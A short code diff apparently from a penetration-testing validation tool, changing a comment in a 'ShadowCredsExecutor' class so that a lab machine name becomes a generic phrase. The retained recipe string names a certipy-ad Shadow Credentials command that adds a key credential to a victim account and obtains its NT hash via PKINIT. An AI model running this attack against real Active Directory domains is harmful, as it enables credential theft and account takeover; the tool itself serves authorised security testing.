@@ -68,7 +68,7 @@ class ShadowCredsExecutor(ValidationExecutor):
     verified_recipe = True
     recipe_ref = ("#66146 SHADOW-CREDS = certipy-ad shadow auto -account <victim$> "
                   "(add msDS-KeyCredentialLink -> PKINIT -> NT hash -> auto-restore) "
-                  "(PROVED braavos$)")
+                  "(lab-proven against a machine account)")
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
